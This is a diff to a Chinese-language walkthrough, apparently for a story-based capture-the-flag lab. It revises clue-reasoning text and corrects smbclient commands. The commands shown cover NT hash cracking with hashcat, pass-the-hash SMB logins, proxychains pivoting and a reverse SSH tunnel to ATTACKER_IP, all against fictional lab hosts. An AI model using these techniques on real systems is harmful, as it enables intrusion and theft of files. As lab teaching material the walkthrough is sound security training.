@@ -88,9 +88,9 @@ curl -b cookie.txt "http://TARGET:8025/inbox"
 
 **推理節點：為什麼「這只是遷移假影」這句官方說法值得懷疑**
 
-三個完全獨立的來源（`welcome.txt` 的新人口頭傳承、`todo.txt` 的系統人員私人待辦、webmail 裡 Records 對全體 handler 的正式公告）對同一件事給出幾乎逐字相同的說法。
+「已知的遷移假影」（known migration artifact）這幾個字，是不同的人在不同時間問到的同一句回答：`reyes_scratch.txt` 裡 Reyes 問了 records 一次、主管兩次，三次都一樣；他寄給 K. Torres 的信裡又一次；N. Okafor 在除役工單串裡也被回了同一句。`welcome.txt`、`todo.txt` 和 Records 的新人公告用詞不同，但意思相同：別管它，別開工單。這些文件都不點出這個一致性，要玩家自己對照。
 
-- **為什麼「純屬巧合/雜訊」站不住腳**：如果真的是各自獨立寫成，措辭不會近乎逐字相同——這只能證明「有人在統一口徑」。
+- **為什麼「純屬巧合/雜訊」站不住腳**：兩個不同單位的人各自去問，得到的字句卻一模一樣——這只能證明「有人在統一口徑」。
 - **但這還不能證明「官方在說謊」**：措辭統一也可能只是官僚惰性複製貼上一份無害的範本，不需要陰謀就能解釋。真正排除得掉「純屬隨機雜訊」的，是第三組線索——這句話剛好只黏著 LONGSHORE 名單裡的名字，而且persist 好幾年（Dumont/Brandt 兩封公文），雜訊不會系統性地只黏著特定幾個名字。
 - **這裡能得出的正確結論**：官方的說法太一致、太方便，一致到不像自然發生的——這是「建立懷疑」，不是「證明說謊」。「失職 vs 刻意淡化」這兩種可能性在這個階段的證據下無法分辨，要等後面才有更多證據。
 
@@ -155,8 +155,8 @@ SELECT * FROM system_migration_log;  -- 第一次點名 ONI Section III / Cmdr. 
 # (a) 破解
 echo 094a00b344f30bd97254e4626887f893 > nt.txt
 hashcat -m 1000 -a 0 nt.txt rockyou.txt      # 094a...:microfilm
-# (b) 不破直接 pass-the-hash（archive 還開著 NTLM/SMBv1）
-smbclient //cairn.internal/confidential -U sysadmin --pw-nt-hash 094a00b344f30bd97254e4626887f893 ...
+# (b) 不破直接 pass-the-hash（hash 放在密碼的位置）
+smbclient //cairn.internal/confidential -U 'sysadmin%094a00b344f30bd97254e4626887f893' --pw-nt-hash ...
 ```
 
 這組 SMB 密碼（`microfilm`）跟 webmail（`sierra117`）、RELAY SSH（`Ldgr-Duty#4471`）三者各不相同——各主機一組，不能靠重用跳步。
@@ -201,18 +201,18 @@ ssh -R 1080 <攻擊機帳號>@ATTACKER_IP -N
 ### 7. SMB 列分享
 
 ```bash
-proxychains4 smbclient -L //cairn.internal/ -U sysadmin%microfilm -m NT1
+proxychains4 smbclient -L //cairn.internal/ -U sysadmin%microfilm
 # public / confidential / backups
 # （不破密碼也行，直接 pass-the-hash）：
-proxychains4 smbclient -L //cairn.internal/ -U sysadmin --pw-nt-hash 094a00b344f30bd97254e4626887f893 -m NT1
+proxychains4 smbclient -L //cairn.internal/ -U 'sysadmin%094a00b344f30bd97254e4626887f893' --pw-nt-hash
 ```
 
-密碼 `microfilm`（或 NT hash `094a…`）是第 5b 步從 relay DB 破出來/取得的，**不是** webmail 或 SSH 那兩組。`-m NT1` 是必要的：archive 的 `smb.conf` 刻意設成 `server min protocol = NT1`（允許 SMBv1），不加這個 flag，現代 smbclient 預設協商不到（新版 client 若報 `NT_STATUS_INVALID_PARAMETER_MIX`，改用 `--option='client min protocol=NT1' --option='client max protocol=NT1'`，效果相同）。
+密碼 `microfilm`（或 NT hash `094a…`）是第 5b 步從 relay DB 破出來/取得的，**不是** webmail 或 SSH 那兩組。不要加 `-m NT1`：archive 的 `smb.conf` 是 `server min protocol = NT1`，意思是**連** SMBv1 都收，但一樣收到 SMB3，預設參數就能連。新版 smbclient 加了 `-m NT1` 反而報 `NT_STATUS_INVALID_PARAMETER_MIX`（用戶端自己的最低版本是 SMB2）。真的要走 SMBv1，用 `--option='client min protocol=NT1' --option='client max protocol=NT1'`。
 
 ### 8. public（guest，免密碼）
 
 ```bash
-proxychains4 smbclient //cairn.internal/public -U guest% -m NT1 -c "ls"
+proxychains4 smbclient //cairn.internal/public -U guest% -c "ls"
 ```
 
 `records_retention_schedule.txt` 值得注意，但要小心不要跟 root 文件的機制講反：一般結案案件 30 年後會被排入銷毀複審排程（Eli/Wren 這類 2517 年結案的案件，30 年後正好落在 2547 年）；**但 disposition-hold 記錄（Farrow/07-B 那份低溫懸置單位）明文排除在這個常規複審排程之外**，只有在「持有系統本身被除役/遷移時」才會一併被拉出來做保管狀態複查——這才是對應 root 文件「SPINDLE 除役的標準檔案檢查把 07-B 列入審查清單」的真正觸發路徑，兩者是平行但不同的機制，只是剛好都落在 2547 年。
@@ -220,7 +220,7 @@ proxychains4 smbclient //cairn.internal/public -U guest% -m NT1 -c "ls"
 ### 9. confidential（`valid users = sysadmin`）
 
 ```bash
-proxychains4 smbclient //cairn.internal/confidential -U sysadmin%microfilm -m NT1 \
+proxychains4 smbclient //cairn.internal/confidential -U sysadmin%microfilm \
   -c "get acquisition_directive_excerpt.txt; get cairn_access_log_extract.txt; \
       get spartan_designation_crosscheck.txt; get cairn_backup_key"
 ```
@@ -242,7 +242,7 @@ archive 的 sshd 被獨立加固過：`PasswordAuthentication no`，連 SMB 的 
 ### 11. backups（guest，操作失誤留下的東西）
 
 ```bash
-proxychains4 smbclient //cairn.internal/backups -U guest% -m NT1 \
+proxychains4 smbclient //cairn.internal/backups -U guest% \
   -c "get casualty_log_partial.txt; get training_roster_fragment.txt; \
       get foia_review_2553.txt; get dependent_notification_fragment.txt; \
       get n.okafor_badge_photo.jpg"
